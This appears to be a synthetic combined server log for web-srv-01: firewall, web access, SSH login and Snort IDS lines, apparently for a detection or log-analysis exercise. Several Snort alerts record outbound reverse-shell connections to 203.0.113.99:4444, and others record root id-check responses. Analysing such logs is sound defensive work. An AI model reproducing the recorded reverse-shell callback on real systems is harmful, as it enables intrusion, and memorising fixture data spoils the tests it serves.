+ Nov 23 10:15:45 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.15 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=56963 PROTO=TCP SPT=45045 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:15:45 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.48 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=20620 PROTO=TCP SPT=56479 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:15:47 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.31 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=39473 PROTO=TCP SPT=64212 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:15:48 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.88 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=25051 PROTO=TCP SPT=53897 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 10.0.2.88 - - [23/Nov/2026:10:15:51 +0000] "GET /profile HTTP/1.1" 200 14752 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 192.168.1.48 - - [23/Nov/2026:10:15:58 +0000] "GET /about.html HTTP/1.1" 200 15287 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[snort_alert.log] 11/23-10:16:00.000000  [**] [1:1000003:1] MALWARE-CNC Outbound Reverse Shell Connection [**] [Classification: A Network Trojan was Detected] [Priority: 1] {TCP} 10.0.1.50:44897 -> 203.0.113.99:4444
+ 192.168.1.48 - - [23/Nov/2026:10:16:01 +0000] "GET /contact HTTP/1.1" 200 11016 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 192.168.1.15 - - [23/Nov/2026:10:16:06 +0000] "GET /products HTTP/1.1" 200 14024 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ 192.168.1.48 - - [23/Nov/2026:10:16:09 +0000] "GET /api/v1/status HTTP/1.1" 200 1816 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[snort_alert.log] 11/23-10:16:11.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 192.168.1.48:58955 -> 10.0.1.50:80
+ 10.0.2.14 - - [23/Nov/2026:10:16:12 +0000] "GET /api/v1/status HTTP/1.1" 200 9336 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 10.0.2.88 - - [23/Nov/2026:10:16:17 +0000] "GET /assets/style.css HTTP/1.1" 200 2188 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 10.0.2.14 - - [23/Nov/2026:10:16:20 +0000] "GET /about.html HTTP/1.1" 200 14784 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 10.0.2.88 - - [23/Nov/2026:10:16:20 +0000] "GET /products HTTP/1.1" 200 15247 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[snort_alert.log] 11/23-10:16:30.000000  [**] [1:1000003:1] MALWARE-CNC Outbound Reverse Shell Connection [**] [Classification: A Network Trojan was Detected] [Priority: 1] {TCP} 10.0.1.50:44898 -> 203.0.113.99:4444
+ 10.0.2.88 - - [23/Nov/2026:10:16:32 +0000] "GET /dashboard HTTP/1.1" 200 9612 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[snort_alert.log] 11/23-10:16:35.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 192.168.1.15:57455 -> 10.0.1.50:80
+ 192.168.1.22 - - [23/Nov/2026:10:16:35 +0000] "GET /products HTTP/1.1" 200 9942 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 192.168.1.22 - - [23/Nov/2026:10:16:36 +0000] "GET /api/v1/status HTTP/1.1" 304 18016 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 10.0.2.31 - - [23/Nov/2026:10:16:39 +0000] "GET /about.html HTTP/1.1" 200 9666 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[auth.log] Nov 23 10:16:40 web-srv-01 sshd[7939]: Accepted publickey for alice from 192.168.1.48 port 43024 ssh2
+ 192.168.1.48 - - [23/Nov/2026:10:16:41 +0000] "GET /profile HTTP/1.1" 304 9210 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ Nov 23 10:16:45 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.14 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=24522 PROTO=TCP SPT=43049 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:16:51 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.14 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=54638 PROTO=TCP SPT=64899 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 192.168.1.15 - - [23/Nov/2026:10:16:51 +0000] "GET /images/logo.png HTTP/1.1" 200 18326 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ Nov 23 10:16:54 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.48 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=39807 PROTO=TCP SPT=53122 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+[snort_alert.log] 11/23-10:16:54.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 192.168.1.22:49485 -> 10.0.1.50:80
+[snort_alert.log] 11/23-10:17:00.000000  [**] [1:1000003:1] MALWARE-CNC Outbound Reverse Shell Connection [**] [Classification: A Network Trojan was Detected] [Priority: 1] {TCP} 10.0.1.50:44899 -> 203.0.113.99:4444
+ 10.0.2.31 - - [23/Nov/2026:10:17:04 +0000] "GET /about.html HTTP/1.1" 200 14406 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[auth.log] Nov 23 10:17:07 web-srv-01 sshd[5835]: Accepted publickey for charlie from 192.168.1.48 port 55789 ssh2
+[snort_alert.log] 11/23-10:17:07.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 10.0.2.31:64111 -> 10.0.1.50:80
+[auth.log] Nov 23 10:17:13 web-srv-01 sshd[3607]: Accepted publickey for sarah from 10.0.2.14 port 54611 ssh2
+ 10.0.2.88 - - [23/Nov/2026:10:17:13 +0000] "GET /api/v1/status HTTP/1.1" 200 14648 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 10.0.2.31 - - [23/Nov/2026:10:17:15 +0000] "GET /about.html HTTP/1.1" 200 18316 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+[snort_alert.log] 11/23-10:17:15.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 10.0.2.14:47049 -> 10.0.1.50:80
+ Nov 23 10:17:15 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.22 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=31503 PROTO=TCP SPT=44910 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+[auth.log] Nov 23 10:17:19 web-srv-01 sshd[6517]: Accepted publickey for sarah from 10.0.2.31 port 41236 ssh2
+[auth.log] Nov 23 10:17:20 web-srv-01 sshd[7798]: Accepted publickey for alice from 10.0.2.88 port 49052 ssh2
+ 10.0.2.14 - - [23/Nov/2026:10:17:22 +0000] "GET /index.html HTTP/1.1" 200 11163 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ 10.0.2.31 - - [23/Nov/2026:10:17:23 +0000] "GET /images/logo.png HTTP/1.1" 200 795 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+[auth.log] Nov 23 10:17:25 web-srv-01 sshd[9409]: Accepted publickey for dev_ops from 10.0.2.14 port 44323 ssh2
+ 192.168.1.15 - - [23/Nov/2026:10:17:29 +0000] "GET /about.html HTTP/1.1" 200 16195 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 10.0.2.14 - - [23/Nov/2026:10:17:34 +0000] "GET /assets/style.css HTTP/1.1" 200 3200 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+[snort_alert.log] 11/23-10:17:35.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 10.0.2.14:57794 -> 10.0.1.50:80
+[auth.log] Nov 23 10:17:43 web-srv-01 sshd[8055]: Accepted publickey for dev_ops from 192.168.1.48 port 42586 ssh2
+ 10.0.2.14 - - [23/Nov/2026:10:17:43 +0000] "GET /profile HTTP/1.1" 200 10687 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 10.0.2.14 - - [23/Nov/2026:10:17:45 +0000] "GET /api/v1/status HTTP/1.1" 200 16267 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 10.0.2.31 - - [23/Nov/2026:10:17:50 +0000] "GET /assets/app.js HTTP/1.1" 304 12944 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ Nov 23 10:17:53 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.88 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=54612 PROTO=TCP SPT=52458 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ 10.0.2.31 - - [23/Nov/2026:10:17:54 +0000] "GET /about.html HTTP/1.1" 200 9957 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 10.0.2.31 - - [23/Nov/2026:10:17:57 +0000] "GET /profile HTTP/1.1" 200 13044 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ 10.0.2.31 - - [23/Nov/2026:10:18:00 +0000] "GET /api/v1/status HTTP/1.1" 304 6841 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ Nov 23 10:18:07 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.22 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=37086 PROTO=TCP SPT=41720 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ 10.0.2.88 - - [23/Nov/2026:10:18:10 +0000] "GET /profile HTTP/1.1" 200 11855 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ Nov 23 10:18:11 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.14 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=10829 PROTO=TCP SPT=42259 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 192.168.1.48 - - [23/Nov/2026:10:18:11 +0000] "GET /assets/style.css HTTP/1.1" 200 6550 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[snort_alert.log] 11/23-10:18:12.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 10.0.2.14:60538 -> 10.0.1.50:80
+ 192.168.1.15 - - [23/Nov/2026:10:18:12 +0000] "GET /products HTTP/1.1" 200 5302 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 10.0.2.88 - - [23/Nov/2026:10:18:17 +0000] "GET /api/v1/status HTTP/1.1" 200 9310 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ Nov 23 10:18:17 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.15 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=57090 PROTO=TCP SPT=58843 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:18:19 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.48 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=29234 PROTO=TCP SPT=51146 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+[auth.log] Nov 23 10:18:19 web-srv-01 sshd[5333]: Accepted publickey for dev_ops from 192.168.1.15 port 44388 ssh2
+ 10.0.2.14 - - [23/Nov/2026:10:18:20 +0000] "GET /api/v1/status HTTP/1.1" 200 994 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ 10.0.2.14 - - [23/Nov/2026:10:18:22 +0000] "GET /images/logo.png HTTP/1.1" 200 8294 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ Nov 23 10:18:24 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.22 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=21696 PROTO=TCP SPT=51395 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:18:26 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.14 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=37189 PROTO=TCP SPT=63809 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ 10.0.2.14 - - [23/Nov/2026:10:18:31 +0000] "GET /api/v1/status HTTP/1.1" 200 13012 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ 192.168.1.22 - - [23/Nov/2026:10:18:39 +0000] "GET /assets/app.js HTTP/1.1" 404 10052 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ Nov 23 10:18:44 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.14 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=59929 PROTO=TCP SPT=61761 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:18:48 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.15 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=17435 PROTO=TCP SPT=43054 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:18:53 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.48 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=16723 PROTO=TCP SPT=44137 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 192.168.1.48 - - [23/Nov/2026:10:18:53 +0000] "GET /profile HTTP/1.1" 200 18267 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+[snort_alert.log] 11/23-10:18:55.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 192.168.1.48:43394 -> 10.0.1.50:80
+ Nov 23 10:18:55 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.15 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=28681 PROTO=TCP SPT=56905 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:18:59 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.15 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=53909 PROTO=TCP SPT=58402 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+[auth.log] Nov 23 10:19:01 web-srv-01 sshd[3184]: Accepted publickey for alice from 192.168.1.22 port 54957 ssh2
+[snort_alert.log] 11/23-10:19:06.000000  [**] [1:2100498:7] GPL ATTACK_RESPONSE id check returned root [**] [Classification: Potentially Bad Traffic] [Priority: 3] {TCP} 10.0.2.14:64558 -> 10.0.1.50:80
+ Nov 23 10:19:16 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.88 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=51105 PROTO=TCP SPT=60464 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:19:19 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.88 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=15175 PROTO=TCP SPT=45570 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0
+ 192.168.1.48 - - [23/Nov/2026:10:19:25 +0000] "GET /index.html HTTP/1.1" 200 7137 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ 10.0.2.88 - - [23/Nov/2026:10:19:30 +0000] "GET /images/logo.png HTTP/1.1" 200 5193 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+[auth.log] Nov 23 10:19:35 web-srv-01 sshd[1430]: Accepted publickey for sarah from 192.168.1.22 port 60372 ssh2
+ 192.168.1.22 - - [23/Nov/2026:10:19:35 +0000] "GET /index.html HTTP/1.1" 304 5986 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ Nov 23 10:19:39 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.14 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=28973 PROTO=TCP SPT=63248 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 10.0.2.14 - - [23/Nov/2026:10:19:40 +0000] "GET /dashboard HTTP/1.1" 200 6489 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ 192.168.1.22 - - [23/Nov/2026:10:19:40 +0000] "GET /contact HTTP/1.1" 200 17893 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Firefox/130.0"
+ Nov 23 10:19:42 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.22 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=21174 PROTO=TCP SPT=59120 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:19:46 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=192.168.1.48 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=31411 PROTO=TCP SPT=42953 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ Nov 23 10:19:47 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.31 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=38977 PROTO=TCP SPT=55236 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 10.0.2.88 - - [23/Nov/2026:10:19:47 +0000] "GET /products HTTP/1.1" 200 16120 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+ 10.0.2.31 - - [23/Nov/2026:10:19:52 +0000] "GET /products HTTP/1.1" 200 12198 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/128.0"
+ Nov 23 10:19:52 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.88 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=55401 PROTO=TCP SPT=48570 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
+ 192.168.1.48 - - [23/Nov/2026:10:19:54 +0000] "GET /assets/style.css HTTP/1.1" 200 15670 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+[auth.log] Nov 23 10:19:57 web-srv-01 sshd[4593]: Accepted publickey for dev_ops from 10.0.2.14 port 51861 ssh2
+ Nov 23 10:19:58 web-srv-01 kernel: [UFW ALLOW] IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=10.0.2.31 DST=10.0.1.50 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=39734 PROTO=TCP SPT=52481 DPT=443 WINDOW=64240 RES=0x00 SYN URGP=0
